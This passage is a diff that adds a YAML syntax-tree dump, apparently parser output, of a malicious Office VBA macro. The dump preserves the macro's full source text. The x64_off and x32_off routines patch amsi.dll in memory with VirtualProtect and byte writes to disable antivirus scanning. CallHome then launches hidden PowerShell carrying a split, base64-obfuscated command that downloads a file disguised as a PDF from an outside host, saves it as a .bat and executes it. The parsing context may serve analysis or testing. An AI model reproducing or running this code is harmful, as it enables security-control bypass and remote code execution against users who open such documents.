+                    type: literal
+                    literal: number
+                    value: '1'
+                - source: Val("&H" & "90")
+                  kind:
+                    type: call
+                    callee:
+                      source: Val
+                      kind:
+                        type: identifier
+                        name: Val
+                    args:
+                    - name: null
+                      value:
+                        source: '"&H" & "90"'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"&H"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '&H'
+                          right:
+                            source: '"90"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '90'
+                explicit_call: false
+            - line: 134
+              kind:
+                type: call
+                callee:
+                  source: ByteSwapper
+                  kind:
+                    type: identifier
+                    name: ByteSwapper
+                args:
+                - source: ByVal (Gregs1 + 1)
+                  kind:
+                    type: by_val
+                    expression:
+                      source: (Gregs1 + 1)
+                      kind:
+                        type: parenthesized
+                        expression:
+                          source: Gregs1 + 1
+                          kind:
+                            type: binary
+                            operator: +
+                            left:
+                              source: Gregs1
+                              kind:
+                                type: identifier
+                                name: Gregs1
+                            right:
+                              source: '1'
+                              kind:
+                                type: literal
+                                literal: number
+                                value: '1'
+                - source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                - source: Val("&H" & "C3")
+                  kind:
+                    type: call
+                    callee:
+                      source: Val
+                      kind:
+                        type: identifier
+                        name: Val
+                    args:
+                    - name: null
+                      value:
+                        source: '"&H" & "C3"'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"&H"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '&H'
+                          right:
+                            source: '"C3"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: C3
+                explicit_call: false
+            - line: 135
+              kind:
+                type: assignment
+                target:
+                  source: Success
+                  kind:
+                    type: identifier
+                    name: Success
+                value:
+                  source: Success + 1
+                  kind:
+                    type: binary
+                    operator: +
+                    left:
+                      source: Success
+                      kind:
+                        type: identifier
+                        name: Success
+                    right:
+                      source: '1'
+                      kind:
+                        type: literal
+                        literal: number
+                        value: '1'
+                set: false
+                explicit_let: false
+        - line: 138
+          kind:
+            type: if_block
+            condition:
+              source: Success = 2
+              kind:
+                type: binary
+                operator: =
+                left:
+                  source: Success
+                  kind:
+                    type: identifier
+                    name: Success
+                right:
+                  source: '2'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '2'
+            then_branch:
+            - line: 139
+              kind:
+                type: call
+                callee:
+                  source: CallHome
+                  kind:
+                    type: identifier
+                    name: CallHome
+                args: []
+                explicit_call: true
+            else_if_branches: []
+            else_branch: []
+    - type: procedure
+      procedure:
+        line: 144
+        end_line: 201
+        name: x32_off
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 146
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: LeakedBoltDll
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+        - line: 148
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: SBMB
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 149
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: SSMB
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 150
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: LeakedPipe
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 151
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: ASBPA
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+        - line: 152
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: Gregs1
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+        - line: 153
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: Gregs2
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+        - line: 155
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: InstructionInStringOffset
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+        - line: 156
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: Success
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+        - line: 158
+          kind:
+            type: assignment
+            target:
+              source: SBMB
+              kind:
+                type: identifier
+                name: SBMB
+            value:
+              source: '"8B450C85" & "C0745A85DB"'
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: '"8B450C85"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: 8B450C85
+                right:
+                  source: '"C0745A85DB"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: C0745A85DB
+            set: false
+            explicit_let: false
+        - line: 159
+          kind:
+            type: assignment
+            target:
+              source: SSMB
+              kind:
+                type: identifier
+                name: SSMB
+            value:
+              source: '"8B550C85D" & "27434837D"'
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: '"8B550C85D"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: 8B550C85D
+                right:
+                  source: '"27434837D"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: 27434837D
+            set: false
+            explicit_let: false
+        - line: 160
+          kind:
+            type: assignment
+            target:
+              source: Gregs2
+              kind:
+                type: identifier
+                name: Gregs2
+            value:
+              source: '300'
+              kind:
+                type: literal
+                literal: number
+                value: '300'
+            set: false
+            explicit_let: false
+        - line: 161
+          kind:
+            type: assignment
+            target:
+              source: Success
+              kind:
+                type: identifier
+                name: Success
+            value:
+              source: '0'
+              kind:
+                type: literal
+                literal: number
+                value: '0'
+            set: false
+            explicit_let: false
+        - line: 163
+          kind:
+            type: assignment
+            target:
+              source: LeakedBoltDll
+              kind:
+                type: identifier
+                name: LeakedBoltDll
+            value:
+              source: LoadDll("amsi.dll", "AmsiUacInitialize")
+              kind:
+                type: call
+                callee:
+                  source: LoadDll
+                  kind:
+                    type: identifier
+                    name: LoadDll
+                args:
+                - name: null
+                  value:
+                    source: '"amsi.dll"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: amsi.dll
+                - name: null
+                  value:
+                    source: '"AmsiUacInitialize"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: AmsiUacInitialize
+            set: false
+            explicit_let: false
+        - line: 165
+          kind:
+            type: assignment
+            target:
+              source: LeakedPipe
+              kind:
+                type: identifier
+                name: LeakedPipe
+            value:
+              source: GetTri(LeakedBoltDll, Gregs2)
+              kind:
+                type: call
+                callee:
+                  source: GetTri
+                  kind:
+                    type: identifier
+                    name: GetTri
+                args:
+                - name: null
+                  value:
+                    source: LeakedBoltDll
+                    kind:
+                      type: identifier
+                      name: LeakedBoltDll
+                - name: null
+                  value:
+                    source: Gregs2
+                    kind:
+                      type: identifier
+                      name: Gregs2
+            set: false
+            explicit_let: false
+        - line: 167
+          kind:
+            type: assignment
+            target:
+              source: InstructionInStringOffset
+              kind:
+                type: identifier
+                name: InstructionInStringOffset
+            value:
+              source: InStr(LeakedPipe, SBMB)
+              kind:
+                type: call
+                callee:
+                  source: InStr
+                  kind:
+                    type: identifier
+                    name: InStr
+                args:
+                - name: null
+                  value:
+                    source: LeakedPipe
+                    kind:
+                      type: identifier
+                      name: LeakedPipe
+                - name: null
+                  value:
+                    source: SBMB
+                    kind:
+                      type: identifier
+                      name: SBMB
+            set: false
+            explicit_let: false
+        - line: 168
+          kind:
+            type: if_block
+            condition:
+              source: InstructionInStringOffset = 0
+              kind:
+                type: binary
+                operator: =
+                left:
+                  source: InstructionInStringOffset
+                  kind:
+                    type: identifier
+                    name: InstructionInStringOffset
+                right:
+                  source: '0'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '0'
+            then_branch: []
+            else_if_branches: []
+            else_branch:
+            - line: 171
+              kind:
+                type: assignment
+                target:
+                  source: ASBPA
+                  kind:
+                    type: identifier
+                    name: ASBPA
+                value:
+                  source: gregs100(LeakedBoltDll, Gregs2, InstructionInStringOffset)
+                  kind:
+                    type: call
+                    callee:
+                      source: gregs100
+                      kind:
+                        type: identifier
+                        name: gregs100
+                    args:
+                    - name: null
+                      value:
+                        source: LeakedBoltDll
+                        kind:
+                          type: identifier
+                          name: LeakedBoltDll
+                    - name: null
+                      value:
+                        source: Gregs2
+                        kind:
+                          type: identifier
+                          name: Gregs2
+                    - name: null
+                      value:
+                        source: InstructionInStringOffset
+                        kind:
+                          type: identifier
+                          name: InstructionInStringOffset
+                set: false
+                explicit_let: false
+            - line: 173
+              kind:
+                type: call
+                callee:
+                  source: Debug.Print
+                  kind:
+                    type: member
+                    target:
+                      source: Debug
+                      kind:
+                        type: identifier
+                        name: Debug
+                    member: Print
+                args:
+                - source: Hex(ASBPA)
+                  kind:
+                    type: call
+                    callee:
+                      source: Hex
+                      kind:
+                        type: identifier
+                        name: Hex
+                    args:
+                    - name: null
+                      value:
+                        source: ASBPA
+                        kind:
+                          type: identifier
+                          name: ASBPA
+                explicit_call: false
+            - line: 175
+              kind:
+                type: assignment
+                target:
+                  source: Result
+                  kind:
+                    type: identifier
+                    name: Result
+                value:
+                  source: VirtualProtect(ByVal ASBPA, 32, 64, 0)
+                  kind:
+                    type: call
+                    callee:
+                      source: VirtualProtect
+                      kind:
+                        type: identifier
+                        name: VirtualProtect
+                    args:
+                    - name: null
+                      value:
+                        source: ByVal ASBPA
+                        kind:
+                          type: by_val
+                          expression:
+                            source: ASBPA
+                            kind:
+                              type: identifier
+                              name: ASBPA
+                    - name: null
+                      value:
+                        source: '32'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '32'
+                    - name: null
+                      value:
+                        source: '64'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '64'
+                    - name: null
+                      value:
+                        source: '0'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '0'
+                set: false
+                explicit_let: false
+            - line: 176
+              kind:
+                type: call
+                callee:
+                  source: ByteSwapper
+                  kind:
+                    type: identifier
+                    name: ByteSwapper
+                args:
+                - source: ByVal (ASBPA + 0)
+                  kind:
+                    type: by_val
+                    expression:
+                      source: (ASBPA + 0)
+                      kind:
+                        type: parenthesized
+                        expression:
+                          source: ASBPA + 0
+                          kind:
+                            type: binary
+                            operator: +
+                            left:
+                              source: ASBPA
+                              kind:
+                                type: identifier
+                                name: ASBPA
+                            right:
+                              source: '0'
+                              kind:
+                                type: literal
+                                literal: number
+                                value: '0'
+                - source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                - source: Val("&H" & "90")
+                  kind:
+                    type: call
+                    callee:
+                      source: Val
+                      kind:
+                        type: identifier
+                        name: Val
+                    args:
+                    - name: null
+                      value:
+                        source: '"&H" & "90"'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"&H"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '&H'
+                          right:
+                            source: '"90"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '90'
+                explicit_call: false
+            - line: 177
+              kind:
+                type: call
+                callee:
+                  source: ByteSwapper
+                  kind:
+                    type: identifier
+                    name: ByteSwapper
+                args:
+                - source: ByVal (ASBPA + 1)
+                  kind:
+                    type: by_val
+                    expression:
+                      source: (ASBPA + 1)
+                      kind:
+                        type: parenthesized
+                        expression:
+                          source: ASBPA + 1
+                          kind:
+                            type: binary
+                            operator: +
+                            left:
+                              source: ASBPA
+                              kind:
+                                type: identifier
+                                name: ASBPA
+                            right:
+                              source: '1'
+                              kind:
+                                type: literal
+                                literal: number
+                                value: '1'
+                - source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                - source: Val("&H" & "31")
+                  kind:
+                    type: call
+                    callee:
+                      source: Val
+                      kind:
+                        type: identifier
+                        name: Val
+                    args:
+                    - name: null
+                      value:
+                        source: '"&H" & "31"'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"&H"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '&H'
+                          right:
+                            source: '"31"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '31'
+                explicit_call: false
+            - line: 178
+              kind:
+                type: call
+                callee:
+                  source: ByteSwapper
+                  kind:
+                    type: identifier
+                    name: ByteSwapper
+                args:
+                - source: ByVal (ASBPA + 2)
+                  kind:
+                    type: by_val
+                    expression:
+                      source: (ASBPA + 2)
+                      kind:
+                        type: parenthesized
+                        expression:
+                          source: ASBPA + 2
+                          kind:
+                            type: binary
+                            operator: +
+                            left:
+                              source: ASBPA
+                              kind:
+                                type: identifier
+                                name: ASBPA
+                            right:
+                              source: '2'
+                              kind:
+                                type: literal
+                                literal: number
+                                value: '2'
+                - source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                - source: Val("&H" & "C0")
+                  kind:
+                    type: call
+                    callee:
+                      source: Val
+                      kind:
+                        type: identifier
+                        name: Val
+                    args:
+                    - name: null
+                      value:
+                        source: '"&H" & "C0"'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"&H"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '&H'
+                          right:
+                            source: '"C0"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: C0
+                explicit_call: false
+            - line: 179
+              kind:
+                type: assignment
+                target:
+                  source: Success
+                  kind:
+                    type: identifier
+                    name: Success
+                value:
+                  source: Success + 1
+                  kind:
+                    type: binary
+                    operator: +
+                    left:
+                      source: Success
+                      kind:
+                        type: identifier
+                        name: Success
+                    right:
+                      source: '1'
+                      kind:
+                        type: literal
+                        literal: number
+                        value: '1'
+                set: false
+                explicit_let: false
+        - line: 182
+          kind:
+            type: assignment
+            target:
+              source: InstructionInStringOffset
+              kind:
+                type: identifier
+                name: InstructionInStringOffset
+            value:
+              source: InStr(LeakedPipe, SSMB)
+              kind:
+                type: call
+                callee:
+                  source: InStr
+                  kind:
+                    type: identifier
+                    name: InStr
+                args:
+                - name: null
+                  value:
+                    source: LeakedPipe
+                    kind:
+                      type: identifier
+                      name: LeakedPipe
+                - name: null
+                  value:
+                    source: SSMB
+                    kind:
+                      type: identifier
+                      name: SSMB
+            set: false
+            explicit_let: false
+        - line: 183
+          kind:
+            type: if_block
+            condition:
+              source: InstructionInStringOffset = 0
+              kind:
+                type: binary
+                operator: =
+                left:
+                  source: InstructionInStringOffset
+                  kind:
+                    type: identifier
+                    name: InstructionInStringOffset
+                right:
+                  source: '0'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '0'
+            then_branch: []
+            else_if_branches: []
+            else_branch:
+            - line: 186
+              kind:
+                type: assignment
+                target:
+                  source: Gregs1
+                  kind:
+                    type: identifier
+                    name: Gregs1
+                value:
+                  source: gregs100(LeakedBoltDll, Gregs2, InstructionInStringOffset)
+                  kind:
+                    type: call
+                    callee:
+                      source: gregs100
+                      kind:
+                        type: identifier
+                        name: gregs100
+                    args:
+                    - name: null
+                      value:
+                        source: LeakedBoltDll
+                        kind:
+                          type: identifier
+                          name: LeakedBoltDll
+                    - name: null
+                      value:
+                        source: Gregs2
+                        kind:
+                          type: identifier
+                          name: Gregs2
+                    - name: null
+                      value:
+                        source: InstructionInStringOffset
+                        kind:
+                          type: identifier
+                          name: InstructionInStringOffset
+                set: false
+                explicit_let: false
+            - line: 188
+              kind:
+                type: call
+                callee:
+                  source: Debug.Print
+                  kind:
+                    type: member
+                    target:
+                      source: Debug
+                      kind:
+                        type: identifier
+                        name: Debug
+                    member: Print
+                args:
+                - source: Hex(Gregs1)
+                  kind:
+                    type: call
+                    callee:
+                      source: Hex
+                      kind:
+                        type: identifier
+                        name: Hex
+                    args:
+                    - name: null
+                      value:
+                        source: Gregs1
+                        kind:
+                          type: identifier
+                          name: Gregs1
+                explicit_call: false
+            - line: 190
+              kind:
+                type: assignment
+                target:
+                  source: Result
+                  kind:
+                    type: identifier
+                    name: Result
+                value:
+                  source: VirtualProtect(ByVal Gregs1, 32, 64, 0)
+                  kind:
+                    type: call
+                    callee:
+                      source: VirtualProtect
+                      kind:
+                        type: identifier
+                        name: VirtualProtect
+                    args:
+                    - name: null
+                      value:
+                        source: ByVal Gregs1
+                        kind:
+                          type: by_val
+                          expression:
+                            source: Gregs1
+                            kind:
+                              type: identifier
+                              name: Gregs1
+                    - name: null
+                      value:
+                        source: '32'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '32'
+                    - name: null
+                      value:
+                        source: '64'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '64'
+                    - name: null
+                      value:
+                        source: '0'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '0'
+                set: false
+                explicit_let: false
+            - line: 191
+              kind:
+                type: call
+                callee:
+                  source: ByteSwapper
+                  kind:
+                    type: identifier
+                    name: ByteSwapper
+                args:
+                - source: ByVal (Gregs1 + 0)
+                  kind:
+                    type: by_val
+                    expression:
+                      source: (Gregs1 + 0)
+                      kind:
+                        type: parenthesized
+                        expression:
+                          source: Gregs1 + 0
+                          kind:
+                            type: binary
+                            operator: +
+                            left:
+                              source: Gregs1
+                              kind:
+                                type: identifier
+                                name: Gregs1
+                            right:
+                              source: '0'
+                              kind:
+                                type: literal
+                                literal: number
+                                value: '0'
+                - source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                - source: Val("&H" & "90")
+                  kind:
+                    type: call
+                    callee:
+                      source: Val
+                      kind:
+                        type: identifier
+                        name: Val
+                    args:
+                    - name: null
+                      value:
+                        source: '"&H" & "90"'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"&H"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '&H'
+                          right:
+                            source: '"90"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '90'
+                explicit_call: false
+            - line: 192
+              kind:
+                type: call
+                callee:
+                  source: ByteSwapper
+                  kind:
+                    type: identifier
+                    name: ByteSwapper
+                args:
+                - source: ByVal (Gregs1 + 1)
+                  kind:
+                    type: by_val
+                    expression:
+                      source: (Gregs1 + 1)
+                      kind:
+                        type: parenthesized
+                        expression:
+                          source: Gregs1 + 1
+                          kind:
+                            type: binary
+                            operator: +
+                            left:
+                              source: Gregs1
+                              kind:
+                                type: identifier
+                                name: Gregs1
+                            right:
+                              source: '1'
+                              kind:
+                                type: literal
+                                literal: number
+                                value: '1'
+                - source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                - source: Val("&H" & "31")
+                  kind:
+                    type: call
+                    callee:
+                      source: Val
+                      kind:
+                        type: identifier
+                        name: Val
+                    args:
+                    - name: null
+                      value:
+                        source: '"&H" & "31"'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"&H"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '&H'
+                          right:
+                            source: '"31"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '31'
+                explicit_call: false
+            - line: 193
+              kind:
+                type: call
+                callee:
+                  source: ByteSwapper
+                  kind:
+                    type: identifier
+                    name: ByteSwapper
+                args:
+                - source: ByVal (Gregs1 + 2)
+                  kind:
+                    type: by_val
+                    expression:
+                      source: (Gregs1 + 2)
+                      kind:
+                        type: parenthesized
+                        expression:
+                          source: Gregs1 + 2
+                          kind:
+                            type: binary
+                            operator: +
+                            left:
+                              source: Gregs1
+                              kind:
+                                type: identifier
+                                name: Gregs1
+                            right:
+                              source: '2'
+                              kind:
+                                type: literal
+                                literal: number
+                                value: '2'
+                - source: '1'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '1'
+                - source: Val("&H" & "D2")
+                  kind:
+                    type: call
+                    callee:
+                      source: Val
+                      kind:
+                        type: identifier
+                        name: Val
+                    args:
+                    - name: null
+                      value:
+                        source: '"&H" & "D2"'
+                        kind:
+                          type: binary
+                          operator: '&'
+                          left:
+                            source: '"&H"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: '&H'
+                          right:
+                            source: '"D2"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: D2
+                explicit_call: false
+            - line: 194
+              kind:
+                type: assignment
+                target:
+                  source: Success
+                  kind:
+                    type: identifier
+                    name: Success
+                value:
+                  source: Success + 1
+                  kind:
+                    type: binary
+                    operator: +
+                    left:
+                      source: Success
+                      kind:
+                        type: identifier
+                        name: Success
+                    right:
+                      source: '1'
+                      kind:
+                        type: literal
+                        literal: number
+                        value: '1'
+                set: false
+                explicit_let: false
+        - line: 197
+          kind:
+            type: if_block
+            condition:
+              source: Success = 2
+              kind:
+                type: binary
+                operator: =
+                left:
+                  source: Success
+                  kind:
+                    type: identifier
+                    name: Success
+                right:
+                  source: '2'
+                  kind:
+                    type: literal
+                    literal: number
+                    value: '2'
+            then_branch:
+            - line: 198
+              kind:
+                type: call
+                callee:
+                  source: CallHome
+                  kind:
+                    type: identifier
+                    name: CallHome
+                args: []
+                explicit_call: true
+            else_if_branches: []
+            else_branch: []
+    - type: procedure
+      procedure:
+        line: 203
+        end_line: 211
+        name: TestOfficeVersion
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 205
+          kind:
+            type: conditional_compilation_block
+            condition:
+              source: Win64
+              kind:
+                type: identifier
+                name: Win64
+            then_branch:
+            - line: 206
+              kind:
+                type: call
+                callee:
+                  source: x64_off
+                  kind:
+                    type: identifier
+                    name: x64_off
+                args: []
+                explicit_call: true
+            else_if_branches:
+            - line: 207
+              condition:
+                source: Win32
+                kind:
+                  type: identifier
+                  name: Win32
+              body:
+              - line: 208
+                kind:
+                  type: call
+                  callee:
+                    source: x32_off
+                    kind:
+                      type: identifier
+                      name: x32_off
+                  args: []
+                  explicit_call: true
+            else_branch: []
+    - type: procedure
+      procedure:
+        line: 213
+        end_line: 231
+        name: CallHome
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 215
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: pInfo
+              dimensions: null
+              with_events: false
+              new: false
+              typ: PROCESS_INFORMATION
+              value: null
+        - line: 216
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: sInfo
+              dimensions: null
+              with_events: false
+              new: false
+              typ: STARTUPINFO
+              value: null
+        - line: 217
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: sNull
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 218
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: lSuccess
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+        - line: 219
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: lRetValue
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+        - line: 220
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: tttt
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 221
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: rrr
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 222
+          kind:
+            type: assignment
+            target:
+              source: rrr
+              kind:
+                type: identifier
+                name: rrr
+            value:
+              source: '"wers"'
+              kind:
+                type: literal
+                literal: string
+                value: wers
+            set: false
+            explicit_let: false
+        - line: 223
+          kind:
+            type: assignment
+            target:
+              source: tttt
+              kind:
+                type: identifier
+                name: tttt
+            value:
+              source: '"po" & rrr & "hell -Windo" & "wStyle H" & "idden -comm" & "and ""$thing = ''JGZpbGVsb2NhdGUgPSAkZW52OkxPQ0FMQVBQREFUQSArICdcVGVtcFx0dHQuYmF0JzsgZnVuY3Rpb'';$glue = ''24gdG9tMSAoICR2YXIxLCAkdmFyMiApIHsgSW1wb3J0LU1vZHVsZSBCaXRzVHJhbnNmZXI7U3RhcnQtQml0c1RyYW5zZmVyIC1Tb3VyY2UgJHZhcjEgLURlc3RpbmF0aW9uICR2YXIyOyhOZXctT2Jq'';$panda = ''ZWN0IC1jb20gU2hlbGwuQXBwbGljYXRpb24pLlNoZWxsRXhlY3V0ZSgkdmFyMik7IH10b20xICdod'';$cat = ''HRwOi8vd3d3LmN5YmVybGVnYWwuY28udWsvZmlsZS9KYW1lc1R1Y2tlci5wZGYnICRmaWxlbG9j'';$test = [System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String($thing + $glue + $panda + $cat + ''YXRlIAoK''));Invoke-Expression -command $test;"""'
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: '"po" & rrr & "hell -Windo" & "wStyle H" & "idden -comm"'
+                  kind:
+                    type: binary
+                    operator: '&'
+                    left:
+                      source: '"po" & rrr & "hell -Windo" & "wStyle H"'
+                      kind:
+                        type: binary
+                        operator: '&'
+                        left:
+                          source: '"po" & rrr & "hell -Windo"'
+                          kind:
+                            type: binary
+                            operator: '&'
+                            left:
+                              source: '"po" & rrr'
+                              kind:
+                                type: binary
+                                operator: '&'
+                                left:
+                                  source: '"po"'
+                                  kind:
+                                    type: literal
+                                    literal: string
+                                    value: po
+                                right:
+                                  source: rrr
+                                  kind:
+                                    type: identifier
+                                    name: rrr
+                            right:
+                              source: '"hell -Windo"'
+                              kind:
+                                type: literal
+                                literal: string
+                                value: hell -Windo
+                        right:
+                          source: '"wStyle H"'
+                          kind:
+                            type: literal
+                            literal: string
+                            value: wStyle H
+                    right:
+                      source: '"idden -comm"'
+                      kind:
+                        type: literal
+                        literal: string
+                        value: idden -comm
+                right:
+                  source: '"and ""$thing = ''JGZpbGVsb2NhdGUgPSAkZW52OkxPQ0FMQVBQREFUQSArICdcVGVtcFx0dHQuYmF0JzsgZnVuY3Rpb'';$glue = ''24gdG9tMSAoICR2YXIxLCAkdmFyMiApIHsgSW1wb3J0LU1vZHVsZSBCaXRzVHJhbnNmZXI7U3RhcnQtQml0c1RyYW5zZmVyIC1Tb3VyY2UgJHZhcjEgLURlc3RpbmF0aW9uICR2YXIyOyhOZXctT2Jq'';$panda = ''ZWN0IC1jb20gU2hlbGwuQXBwbGljYXRpb24pLlNoZWxsRXhlY3V0ZSgkdmFyMik7IH10b20xICdod'';$cat = ''HRwOi8vd3d3LmN5YmVybGVnYWwuY28udWsvZmlsZS9KYW1lc1R1Y2tlci5wZGYnICRmaWxlbG9j'';$test = [System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String($thing + $glue + $panda + $cat + ''YXRlIAoK''));Invoke-Expression -command $test;"""'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: and "$thing = 'JGZpbGVsb2NhdGUgPSAkZW52OkxPQ0FMQVBQREFUQSArICdcVGVtcFx0dHQuYmF0JzsgZnVuY3Rpb';$glue = '24gdG9tMSAoICR2YXIxLCAkdmFyMiApIHsgSW1wb3J0LU1vZHVsZSBCaXRzVHJhbnNmZXI7U3RhcnQtQml0c1RyYW5zZmVyIC1Tb3VyY2UgJHZhcjEgLURlc3RpbmF0aW9uICR2YXIyOyhOZXctT2Jq';$panda = 'ZWN0IC1jb20gU2hlbGwuQXBwbGljYXRpb24pLlNoZWxsRXhlY3V0ZSgkdmFyMik7IH10b20xICdod';$cat = 'HRwOi8vd3d3LmN5YmVybGVnYWwuY28udWsvZmlsZS9KYW1lc1R1Y2tlci5wZGYnICRmaWxlbG9j';$test = [System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String($thing + $glue + $panda + $cat + 'YXRlIAoK'));Invoke-Expression -command $test;"
+            set: false
+            explicit_let: false
+        - line: 224
+          kind:
+            type: assignment
+            target:
+              source: lSuccess
+              kind:
+                type: identifier
+                name: lSuccess
+            value:
+              source: CreateProcess(sNull, tttt, ByVal 0&, ByVal 0&, 1&, CREATE_NEW_CONSOLE, ByVal 0&, sNull, sInfo, pInfo)
+              kind:
+                type: call
+                callee:
+                  source: CreateProcess
+                  kind:
+                    type: identifier
+                    name: CreateProcess
+                args:
+                - name: null
+                  value:
+                    source: sNull
+                    kind:
+                      type: identifier
+                      name: sNull
+                - name: null
+                  value:
+                    source: tttt
+                    kind:
+                      type: identifier
+                      name: tttt
+                - name: null
+                  value:
+                    source: ByVal 0&
+                    kind:
+                      type: by_val
+                      expression:
+                        source: 0&
+                        kind:
+                          type: literal
+                          literal: number
+                          value: 0&
+                - name: null
+                  value:
+                    source: ByVal 0&
+                    kind:
+                      type: by_val
+                      expression:
+                        source: 0&
+                        kind:
+                          type: literal
+                          literal: number
+                          value: 0&
+                - name: null
+                  value:
+                    source: 1&
+                    kind:
+                      type: literal
+                      literal: number
+                      value: 1&
+                - name: null
+                  value:
+                    source: CREATE_NEW_CONSOLE
+                    kind:
+                      type: identifier
+                      name: CREATE_NEW_CONSOLE
+                - name: null
+                  value:
+                    source: ByVal 0&
+                    kind:
+                      type: by_val
+                      expression:
+                        source: 0&
+                        kind:
+                          type: literal
+                          literal: number
+                          value: 0&
+                - name: null
+                  value:
+                    source: sNull
+                    kind:
+                      type: identifier
+                      name: sNull
+                - name: null
+                  value:
+                    source: sInfo
+                    kind:
+                      type: identifier
+                      name: sInfo
+                - name: null
+                  value:
+                    source: pInfo
+                    kind:
+                      type: identifier
+                      name: pInfo
+            set: false
+            explicit_let: false
+        - line: 226
+          kind:
+            type: assignment
+            target:
+              source: lRetValue
+              kind:
+                type: identifier
+                name: lRetValue
+            value:
+              source: CloseHandle(pInfo.hThread)
+              kind:
+                type: call
+                callee:
+                  source: CloseHandle
+                  kind:
+                    type: identifier
+                    name: CloseHandle
+                args:
+                - name: null
+                  value:
